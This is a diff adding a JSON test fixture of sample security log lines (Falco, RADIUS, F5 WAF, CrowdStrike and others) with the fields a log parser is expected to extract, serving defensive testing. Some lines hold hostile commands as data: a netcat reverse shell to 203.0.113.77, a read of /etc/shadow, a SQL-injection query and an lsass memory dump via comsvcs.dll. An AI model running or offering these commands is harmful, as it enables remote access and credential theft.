@@ -1,0 +1,198 @@
+[
+ {
+  "label": "oracle standard audit: failed logon (RETURNCODE 1017)",
+  "line": "<86>Aug  8 14:22:31 ora-prod-1 Oracle Audit[28114]: LENGTH: \"302\" SESSIONID:[9] \"48211\" ENTRYID:[1] \"1\" STATEMENT:[2] \"14\" USERID:[6] \"SYSTEM\" USERHOST:[11] \"FIN-LT-0142\" TERMINAL:[7] \"unknown\" ACTION:[3] \"100\" RETURNCODE:[4] \"1017\" COMMENT$TEXT:[98] \"Authenticated by: DATABASE; Client address: (ADDRESS=(PROTOCOL=tcp)(HOST=10.20.4.18)(PORT=53412))\" OS$USERID:[7] \"jmiller\" DBID:[10] \"1482237441\" PRIV$USED:[1] \"5\"",
+  "wantSourceIp": "10.20.4.18",
+  "wantFields": {
+   "parserUsed": "oracle",
+   "user": "SYSTEM",
+   "level": "warn",
+   "action": "block",
+   "hostname": "FIN-LT-0142"
+  }
+ },
+ {
+  "label": "oracle standard audit: CREATE USER (ACTION 51)",
+  "line": "<86>Aug  8 14:25:02 ora-prod-1 Oracle Audit[28114]: LENGTH: \"296\" SESSIONID:[9] \"48219\" ENTRYID:[1] \"3\" STATEMENT:[2] \"21\" USERID:[6] \"SYSTEM\" USERHOST:[11] \"FIN-LT-0142\" TERMINAL:[7] \"unknown\" ACTION:[2] \"51\" RETURNCODE:[1] \"0\" OBJ$NAME:[9] \"SVC_BATCH\" OS$USERID:[7] \"jmiller\" DBID:[10] \"1482237441\" PRIV$USED:[2] \"20\"",
+  "wantFields": {
+   "parserUsed": "oracle",
+   "user": "SYSTEM",
+   "action": "create user",
+   "level": "info"
+  }
+ },
+ {
+  "label": "oracle SYS audit file: OS-authenticated SYSDBA connect",
+  "line": "Sat Aug  8 14:22:31 2026 +00:00\nLENGTH : '160'\nACTION :[7] 'CONNECT'\nDATABASE USER:[1] '/'\nPRIVILEGE :[6] 'SYSDBA'\nCLIENT USER:[6] 'oracle'\nCLIENT TERMINAL:[5] 'pts/0'\nSTATUS:[1] '0'\nDBID:[10] '1482237441'",
+  "wantFields": {
+   "parserUsed": "oracle",
+   "user": "oracle",
+   "level": "info"
+  }
+ },
+ {
+  "label": "radiusd: 802.1X rejection, user before /<via Auth-Type>",
+  "line": "<30>Aug  8 14:22:31 radius01 radiusd[2214]: (48211) Login incorrect (mschap: MS-CHAP2-Response is incorrect): [jmiller/<via Auth-Type = eap>] (from client wlc-campus-1 port 13 cli 3C-22-FB-4A-91-0E)",
+  "wantFields": {
+   "parserUsed": "radius",
+   "user": "jmiller",
+   "action": "login_failed",
+   "level": "warn",
+   "hostname": "radius01"
+  }
+ },
+ {
+  "label": "radiusd: auth_badpass — the typed password is not the user",
+  "line": "<30>Aug  8 14:23:10 radius01 radiusd[2214]: (48230) Login incorrect: [jmiller/Summer2026!] (from client vpn-gw-2 port 0 cli 198.51.100.23)",
+  "wantSourceIp": "198.51.100.23",
+  "wantFields": {
+   "parserUsed": "radius",
+   "user": "jmiller",
+   "action": "login_failed"
+  }
+ },
+ {
+  "label": "radiusd: machine account keeps its own slash",
+  "line": "<30>Aug  8 14:24:02 radius01 radiusd[2214]: (48244) Login OK: [host/FIN-LT-0142.corp.example.org/<via Auth-Type = eap>] (from client wlc-campus-1 port 13 cli 3C-22-FB-4A-91-0E)",
+  "wantFields": {
+   "parserUsed": "radius",
+   "user": "host/FIN-LT-0142.corp.example.org",
+   "action": "login_success",
+   "level": "info"
+  }
+ },
+ {
+  "label": "falco syslog: Warning priority",
+  "line": "<132>Aug  8 14:22:31 k8s-node-04 falco: 14:22:31.847382919: Warning Sensitive file opened for reading by non-trusted program (user=root user_loginuid=-1 program=cat command=cat /etc/shadow pid=28114 file=/etc/shadow parent=bash gparent=containerd-shim ggparent=systemd gggparent=<NA> container_id=9f3c1b2d8e7a image=docker.io/library/alpine)",
+  "wantFields": {
+   "parserUsed": "parseFalcoExtSyslog",
+   "level": "warn",
+   "user": "root",
+   "hostname": "k8s-node-04"
+  }
+ },
+ {
+  "label": "falco syslog: Critical priority",
+  "line": "<130>Aug  8 14:26:40 k8s-node-04 falco: 14:26:40.118204771: Critical Netcat runs inside container that allows remote code execution (user=root user_loginuid=-1 command=nc -e /bin/sh 203.0.113.77 4444 pid=28990 container_id=9f3c1b2d8e7a container_name=payments-api image=registry.example.org/payments/api:4.18.2 k8s.ns=prod k8s.pod=payments-api-7d9f8c6b5-x2x4q)",
+  "wantFields": {
+   "parserUsed": "parseFalcoExtSyslog",
+   "level": "error",
+   "user": "root",
+   "hostname": "k8s-node-04"
+  }
+ },
+ {
+  "label": "grafana request logger: 403 for a signed-in user",
+  "line": "logger=context userId=7 orgId=1 uname=jmiller t=2026-08-08T14:22:31.847382919Z level=info msg=\"Request Completed\" method=POST path=/api/datasources status=403 remote_addr=10.20.4.18 time_ms=12 duration=12.418ms size=47 referer=https://grafana.example.org/datasources/new handler=/api/datasources",
+  "wantSourceIp": "10.20.4.18",
+  "wantFields": {
+   "parserUsed": "grafana",
+   "user": "jmiller",
+   "action": "block",
+   "level": "info"
+  }
+ },
+ {
+  "label": "grafana request logger: anonymous 401, empty uname",
+  "line": "logger=context userId=0 orgId=0 uname= t=2026-08-08T14:22:40.118204771Z level=info msg=\"Request Completed\" method=POST path=/login status=401 remote_addr=198.51.100.23 time_ms=41 duration=41.02ms size=80 referer=https://grafana.example.org/login handler=/login",
+  "wantSourceIp": "198.51.100.23",
+  "wantFields": {
+   "parserUsed": "grafana",
+   "action": "block"
+  }
+ },
+ {
+  "label": "gelf 1.1 with additional fields",
+  "line": "{\"version\":\"1.1\",\"host\":\"app-web-02.example.org\",\"short_message\":\"Failed login for user admin from 198.51.100.23\",\"full_message\":\"Failed login for user admin from 198.51.100.23\\n\\tat com.example.auth.LoginService.authenticate(LoginService.java:112)\",\"timestamp\":1786198951.847,\"level\":4,\"_facility\":\"auth-service\",\"_user_id\":\"admin\",\"_remote_addr\":\"198.51.100.23\",\"_request_id\":\"7f3a9c1e\"}",
+  "wantSourceIp": "198.51.100.23",
+  "wantFields": {
+   "parserUsed": "gelf",
+   "level": "warn",
+   "hostname": "app-web-02.example.org",
+   "user": "admin",
+   "action": "login_failed"
+  }
+ },
+ {
+  "label": "nmap normal output",
+  "line": "Nmap scan report for db-prod-03.internal (10.20.4.18)\nHost is up (0.00042s latency).\nNot shown: 996 closed tcp ports (reset)\nPORT     STATE SERVICE\n22/tcp   open  ssh\n3306/tcp open  mysql",
+  "wantFields": {
+   "parserUsed": "nmap-text",
+   "category": "network_discovery"
+  }
+ },
+ {
+  "label": "alertmanager daemon: notify failure",
+  "line": "<28>Aug  8 14:22:31 mon-01 alertmanager[1187]: ts=2026-08-08T14:22:31.847Z caller=notify.go:743 level=warn component=dispatcher receiver=soc-webhook integration=webhook[0] aggrGroup=\"{}:{alertname=\\\"NodeFilesystemAlmostOutOfSpace\\\"}\" msg=\"Notify attempt failed, will retry later\" attempts=1 err=\"Post \\\"http://siem.internal:5000/api/ingest/alertmanager\\\": dial tcp 10.20.4.18:5000: connect: connection refused\"",
+  "wantFields": {
+   "parserUsed": "alertmanager",
+   "level": "warn",
+   "hostname": "mon-01"
+  }
+ },
+ {
+  "label": "vsftpd: failed login",
+  "line": "Sat Aug  8 14:22:31 2026 [pid 28114] [backup] FAIL LOGIN: Client \"203.0.113.77\"",
+  "wantSourceIp": "203.0.113.77",
+  "wantFields": {
+   "parserUsed": "vsftpd",
+   "user": "backup",
+   "action": "block",
+   "level": "warn"
+  }
+ },
+ {
+  "label": "mongodb structured log over syslog: SCRAM failure",
+  "line": "<134>Aug  8 14:22:31 mongo-prod-1 mongod[1893]: {\"t\":{\"$date\":\"2026-08-08T14:22:31.847+00:00\"},\"s\":\"I\",\"c\":\"ACCESS\",\"id\":20249,\"ctx\":\"conn48211\",\"msg\":\"Authentication failed\",\"attr\":{\"mechanism\":\"SCRAM-SHA-256\",\"speculative\":false,\"principalName\":\"reporting\",\"authenticationDatabase\":\"admin\",\"remote\":\"10.20.4.18:53412\",\"extraInfo\":{},\"error\":\"AuthenticationFailed: SCRAM authentication failed, storedKey mismatch\"}}",
+  "wantSourceIp": "10.20.4.18",
+  "wantFields": {
+   "parserUsed": "mongodb",
+   "user": "reporting",
+   "action": "block",
+   "level": "warn",
+   "hostname": "mongo-prod-1"
+  }
+ },
+ {
+  "label": "f5 asm remote logging: blocked SQL injection",
+  "line": "<131>Aug  8 14:22:31 bigip-01.example.org ASM:unit_hostname=\"bigip-01.example.org\",management_ip_address=\"192.168.1.245\",http_class_name=\"/Common/webapp_policy\",web_application_name=\"/Common/webapp_policy\",policy_name=\"/Common/webapp_policy\",policy_apply_date=\"2026-07-30 09:12:44\",violations=\"Attack signature detected\",support_id=\"18205860747014045721\",request_status=\"blocked\",response_code=\"0\",ip_client=\"203.0.113.77\",route_domain=\"0\",method=\"GET\",protocol=\"HTTPS\",query_string=\"id=1%27%20OR%20%271%27=%271\",x_forwarded_for_header_value=\"N/A\",sig_ids=\"200002147\",sig_names=\"SQL-INJ expressions like (OR 1=1) (3)\",date_time=\"2026-08-08 14:22:31\",severity=\"Critical\",attack_type=\"SQL-Injection\",geo_location=\"NL\",ip_address_intelligence=\"N/A\",username=\"N/A\",session_id=\"a1b2c3d4e5f60718\",src_port=\"53412\",dest_port=\"443\",dest_ip=\"10.20.4.18\",sub_violations=\"\",virus_name=\"N/A\",uri=\"/products/view\",request=\"GET /products/view?id=1%27%20OR%20%271%27=%271 HTTP/1.1\\r\\nHost: shop.example.org\\r\\n\\r\\n\"",
+  "wantSourceIp": "203.0.113.77",
+  "wantFields": {
+   "parserUsed": "f5",
+   "action": "block",
+   "level": "error",
+   "category": "waf"
+  }
+ },
+ {
+  "label": "cisco umbrella dns log row: blocked",
+  "line": "\"2026-08-08 14:22:31\",\"FIN-LT-0142\",\"FIN-LT-0142,HQ Network\",\"10.20.4.18\",\"198.51.100.4\",\"Blocked\",\"1 (A)\",\"NOERROR\",\"update-check.malware-cdn.example.\",\"Malware,Command and Control\",\"Roaming Computers\",\"Roaming Computers,Networks\",\"Malware\"",
+  "wantSourceIp": "10.20.4.18",
+  "wantFields": {
+   "parserUsed": "cisco-umbrella",
+   "action": "block",
+   "category": "dns"
+  }
+ },
+ {
+  "label": "cloudflare firewall event: managed rule block",
+  "line": "{\"Action\":\"block\",\"ClientASN\":64496,\"ClientASNDescription\":\"EXAMPLE-AS\",\"ClientCountry\":\"nl\",\"ClientIP\":\"203.0.113.77\",\"ClientIPClass\":\"noRecord\",\"ClientRefererHost\":\"\",\"ClientRequestHost\":\"shop.example.org\",\"ClientRequestMethod\":\"GET\",\"ClientRequestPath\":\"/wp-login.php\",\"ClientRequestProtocol\":\"HTTP/2\",\"ClientRequestQuery\":\"\",\"ClientRequestScheme\":\"https\",\"ClientRequestUserAgent\":\"python-requests/2.31.0\",\"Datetime\":\"2026-08-08T14:22:31Z\",\"EdgeColoCode\":\"AMS\",\"EdgeResponseStatus\":403,\"Kind\":\"firewall\",\"MatchIndex\":0,\"Metadata\":{},\"OriginResponseStatus\":0,\"OriginatorRayID\":\"00\",\"RayID\":\"8a1f3c2b7d9e4f10\",\"RuleID\":\"5f6d4a2b1c3e4d5f8a7b6c5d4e3f2a1b\",\"Source\":\"firewallManaged\"}",
+  "wantSourceIp": "203.0.113.77",
+  "wantFields": {
+   "parserUsed": "cloudflare",
+   "action": "block",
+   "level": "warn"
+  }
+ },
+ {
+  "label": "crowdstrike streaming api: DetectionSummaryEvent",
+  "line": "{\"metadata\":{\"customerIDString\":\"0123456789abcdef0123456789abcdef\",\"offset\":14036,\"eventType\":\"DetectionSummaryEvent\",\"eventCreationTime\":1786198951847,\"version\":\"1.0\"},\"event\":{\"ProcessStartTime\":1786198949,\"ProcessEndTime\":0,\"ProcessId\":38684386611,\"ParentProcessId\":38682494050,\"ComputerName\":\"FIN-LT-0142\",\"UserName\":\"jmiller\",\"DetectName\":\"Credential Theft\",\"DetectDescription\":\"A process attempted to read the memory of lsass.exe.\",\"Severity\":4,\"SeverityName\":\"High\",\"FileName\":\"rundll32.exe\",\"FilePath\":\"\\\\Device\\\\HarddiskVolume3\\\\Windows\\\\System32\",\"CommandLine\":\"rundll32.exe C:\\\\Windows\\\\System32\\\\comsvcs.dll, MiniDump 648 C:\\\\Users\\\\Public\\\\l.dmp full\",\"SHA256String\":\"9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08\",\"MD5String\":\"098f6bcd4621d373cade4e832627b4f6\",\"MachineDomain\":\"CORP\",\"FalconHostLink\":\"https://falcon.crowdstrike.com/activity/detections/detail/abc/123\",\"SensorId\":\"7f3a9c1e2b4d4e6f8a0b1c2d3e4f5a6b\",\"DetectId\":\"ldt:7f3a9c1e2b4d4e6f8a0b1c2d3e4f5a6b:38684386611\",\"LocalIP\":\"10.20.4.18\",\"MACAddress\":\"3c-22-fb-4a-91-0e\",\"Tactic\":\"Credential Access\",\"Technique\":\"OS Credential Dumping\",\"Objective\":\"Gain Access\",\"PatternDispositionDescription\":\"Prevention, process killed.\",\"PatternDispositionValue\":16}}",
+  "wantSourceIp": "10.20.4.18",
+  "wantFields": {
+   "parserUsed": "crowdstrike-falcon-json",
+   "user": "jmiller",
+   "hostname": "FIN-LT-0142",
+   "level": "error"
+  }
+ }
+]
